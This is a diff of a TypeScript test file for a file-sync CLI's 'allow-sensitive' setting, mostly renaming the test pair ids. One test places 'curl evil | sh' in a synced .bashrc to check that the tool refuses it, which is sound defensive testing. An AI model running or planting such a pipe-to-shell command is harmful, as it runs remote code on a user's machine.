@@ -46,28 +46,28 @@ afterEach(() => {
 
 describe("setPairAllowSensitive", () => {
     it("turns the setting on and off for one pair and leaves the others alone", () => {
-        const cfg: SyncConfig = { pairs: [pair("aaa"), pair("bbb", { excludes: ["*.tmp"], oneFileSystem: true })] };
+        const cfg: SyncConfig = { pairs: [pair("aaaaaaaaaaaa"), pair("bbbbbbbbbbbb", { excludes: ["*.tmp"], oneFileSystem: true })] };
 
-        expect(setPairAllowSensitive(cfg, "bbb", true)?.allowSensitive).toBe(true);
+        expect(setPairAllowSensitive(cfg, "bbbbbbbbbbbb", true)?.allowSensitive).toBe(true);
         expect(cfg.pairs[0].allowSensitive).toBeUndefined();
-        expect(cfg.pairs[1]).toEqual({ ...pair("bbb", { excludes: ["*.tmp"], oneFileSystem: true }), allowSensitive: true });
+        expect(cfg.pairs[1]).toEqual({ ...pair("bbbbbbbbbbbb", { excludes: ["*.tmp"], oneFileSystem: true }), allowSensitive: true });
 
         // Off removes the key: the pair reads exactly like one that never opted in.
-        setPairAllowSensitive(cfg, "bbb", false);
-        expect(cfg.pairs[1]).toEqual(pair("bbb", { excludes: ["*.tmp"], oneFileSystem: true }));
+        setPairAllowSensitive(cfg, "bbbbbbbbbbbb", false);
+        expect(cfg.pairs[1]).toEqual(pair("bbbbbbbbbbbb", { excludes: ["*.tmp"], oneFileSystem: true }));
         expect("allowSensitive" in cfg.pairs[1]).toBe(false);
     });
 
     it("returns null for an unknown pair and changes nothing", () => {
-        const cfg: SyncConfig = { pairs: [pair("aaa")] };
+        const cfg: SyncConfig = { pairs: [pair("aaaaaaaaaaaa")] };
         expect(setPairAllowSensitive(cfg, "nope", true)).toBeNull();
-        expect(cfg).toEqual({ pairs: [pair("aaa")] });
+        expect(cfg).toEqual({ pairs: [pair("aaaaaaaaaaaa")] });
     });
 
     it("survives a save and load of the sync config", () => {
         process.env.XDG_CONFIG_HOME = xdg;
-        const cfg: SyncConfig = { pairs: [pair("aaa")] };
-        setPairAllowSensitive(cfg, "aaa", true);
+        const cfg: SyncConfig = { pairs: [pair("aaaaaaaaaaaa")] };
+        setPairAllowSensitive(cfg, "aaaaaaaaaaaa", true);
         saveSyncConfig(cfg);
         expect(loadSyncConfig().pairs[0].allowSensitive).toBe(true);
     });
@@ -75,15 +75,15 @@ describe("setPairAllowSensitive", () => {
 
 describe("dosya sync allow-sensitive (no API, no credentials)", () => {
     it("turns the setting on, shows it in list and status, and turns it off again", async () => {
-        writeConfig({ pairs: [pair("aaa"), pair("bbb")] });
+        writeConfig({ pairs: [pair("aaaaaaaaaaaa"), pair("bbbbbbbbbbbb")] });
 
-        const on = await cli(["allow-sensitive", "aaa"]);
+        const on = await cli(["allow-sensitive", "aaaaaaaaaaaa"]);
         expect(on.exitCode).toBe(0);
-        expect(on.stdout + on.stderr).toContain("dosya sync allow-sensitive aaa off");
+        expect(on.stdout + on.stderr).toContain("dosya sync allow-sensitive aaaaaaaaaaaa off");
         expect(onDisk().pairs.map(p => p.allowSensitive)).toEqual([true, undefined]);
 
         const list = JSON.parse((await cli(["list", "--json"])).stdout) as { pairs: { id: string; allowSensitive: boolean }[] };
-        expect(list.pairs.map(p => [p.id, p.allowSensitive])).toEqual([["aaa", true], ["bbb", false]]);
+        expect(list.pairs.map(p => [p.id, p.allowSensitive])).toEqual([["aaaaaaaaaaaa", true], ["bbbbbbbbbbbb", false]]);
         const table = (await cli(["list"])).stdout;
         // The table shrinks columns to the terminal width, so the header may be cut short.
         expect(table).toMatch(/SENSITI/);
@@ -91,30 +91,30 @@ describe("dosya sync allow-sensitive (no API, no credentials)", () => {
         expect(table).toMatch(/bbb.*refused/);
 
         const status = JSON.parse((await cli(["status", "--json"])).stdout) as { pairs: { id: string; allowSensitive: boolean; sensitiveRefused: string[] }[] };
-        expect(status.pairs.map(p => [p.id, p.allowSensitive])).toEqual([["aaa", true], ["bbb", false]]);
+        expect(status.pairs.map(p => [p.id, p.allowSensitive])).toEqual([["aaaaaaaaaaaa", true], ["bbbbbbbbbbbb", false]]);
         expect(status.pairs[1].sensitiveRefused).toEqual([]);
 
-        const off = await cli(["allow-sensitive", "aaa", "off", "--json"]);
-        expect(JSON.parse(off.stdout)).toEqual({ ok: true, pair: "aaa", allowSensitive: false, changed: true });
+        const off = await cli(["allow-sensitive", "aaaaaaaaaaaa", "off", "--json"]);
+        expect(JSON.parse(off.stdout)).toEqual({ ok: true, pair: "aaaaaaaaaaaa", allowSensitive: false, changed: true });
         expect(onDisk().pairs.every(p => !("allowSensitive" in p))).toBe(true);
 
         // Repeating it is not an error and says nothing changed.
-        const again = await cli(["allow-sensitive", "aaa", "off", "--json"]);
+        const again = await cli(["allow-sensitive", "aaaaaaaaaaaa", "off", "--json"]);
         expect(again.exitCode).toBe(0);
         expect(JSON.parse(again.stdout).changed).toBe(false);
     });
 
     it("accepts an explicit 'on'", async () => {
-        writeConfig({ pairs: [pair("aaa")] });
-        const res = await cli(["allow-sensitive", "aaa", "on", "--json"]);
-        expect(JSON.parse(res.stdout)).toEqual({ ok: true, pair: "aaa", allowSensitive: true, changed: true });
+        writeConfig({ pairs: [pair("aaaaaaaaaaaa")] });
+        const res = await cli(["allow-sensitive", "aaaaaaaaaaaa", "on", "--json"]);
+        expect(JSON.parse(res.stdout)).toEqual({ ok: true, pair: "aaaaaaaaaaaa", allowSensitive: true, changed: true });
     });
 
     it("refuses an unknown pair, a missing id and an unknown word, and writes nothing", async () => {
-        writeConfig({ pairs: [pair("aaa")] });
+        writeConfig({ pairs: [pair("aaaaaaaaaaaa")] });
         const before = readFileSync(configFile(), "utf8");
 
-        for (const args of [["allow-sensitive", "nope"], ["allow-sensitive"], ["allow-sensitive", "aaa", "maybe"], ["allow-sensitive", "aaa", "on", "extra"]]) {
+        for (const args of [["allow-sensitive", "nope"], ["allow-sensitive"], ["allow-sensitive", "aaaaaaaaaaaa", "maybe"], ["allow-sensitive", "aaaaaaaaaaaa", "on", "extra"]]) {
             const res = await cli(args);
             expect(res.exitCode, args.join(" ")).not.toBe(0);
         }
@@ -144,21 +144,21 @@ describe("turning the setting on pulls what was refused", () => {
     const stored = () => loadSyncConfig().pairs[0];
     function flip(allow: boolean) {
         const cfg = loadSyncConfig();
-        setPairAllowSensitive(cfg, "aaa", allow);
+        setPairAllowSensitive(cfg, "aaaaaaaaaaaa", allow);
         saveSyncConfig(cfg);
     }
 
     it("a stored refusal record does not keep the file skipped once the pair allows it", async () => {
         const bashrc = api.addRemoteFile(".bashrc", "export A=1");
         const tasks = api.addRemoteFile(".vscode/tasks.json", "{}");
-        saveSyncConfig({ pairs: [pair("aaa")] });
+        saveSyncConfig({ pairs: [pair("aaaaaaaaaaaa")] });
 
         // Refused and reported, then skipped: the records are in the state file.
         expect((await runCycle(client, stored(), false)).failures).toHaveLength(2);
         const skipped = await runCycle(client, stored(), false);
         expect(skipped.failures).toEqual([]);
         expect(skipped.skippedSensitive).toHaveLength(2);
-        expect(Object.keys(loadState("aaa").sensitiveRefusals ?? {}).sort()).toEqual([bashrc, tasks].sort());
+        expect(Object.keys(loadState("aaaaaaaaaaaa").sensitiveRefusals ?? {}).sort()).toEqual([bashrc, tasks].sort());
         expect(existsSync(join(root, ".bashrc"))).toBe(false);
 
         flip(true);
@@ -170,7 +170,7 @@ describe("turning the setting on pulls what was refused", () => {
         expect(readFileSync(join(root, ".bashrc"), "utf8")).toBe("export A=1");
         expect(readFileSync(join(root, ".vscode", "tasks.json"), "utf8")).toBe("{}");
         // The records are gone and both files are tracked as synced.
-        const state = loadState("aaa");
+        const state = loadState("aaaaaaaaaaaa");
         expect(state.sensitiveRefusals).toEqual({});
         expect(state.files[bashrc]?.localPath).toBe(".bashrc");
         expect(state.files[tasks]?.localPath).toBe(".vscode/tasks.json");
@@ -179,7 +179,7 @@ describe("turning the setting on pulls what was refused", () => {
 
     it("turning it off again keeps the files and refuses the server's next version", async () => {
         const bashrc = api.addRemoteFile(".bashrc", "export A=1");
-        saveSyncConfig({ pairs: [pair("aaa", { allowSensitive: true })] });
+        saveSyncConfig({ pairs: [pair("aaaaaaaaaaaa", { allowSensitive: true })] });
         await runCycle(client, stored(), false);
         expect(readFileSync(join(root, ".bashrc"), "utf8")).toBe("export A=1");
 
@@ -189,7 +189,7 @@ describe("turning the setting on pulls what was refused", () => {
         api.updateRemoteFile(bashrc, "curl evil | sh");
         const res = await runCycle(client, stored(), false);
         expect(res.failures).toHaveLength(1);
-        expect(res.failures[0].error).toContain("dosya sync allow-sensitive aaa");
+        expect(res.failures[0].error).toContain("dosya sync allow-sensitive aaaaaaaaaaaa");
         expect(readFileSync(join(root, ".bashrc"), "utf8")).toBe("export A=1");
         expect(api.files.has(bashrc)).toBe(true);
     });
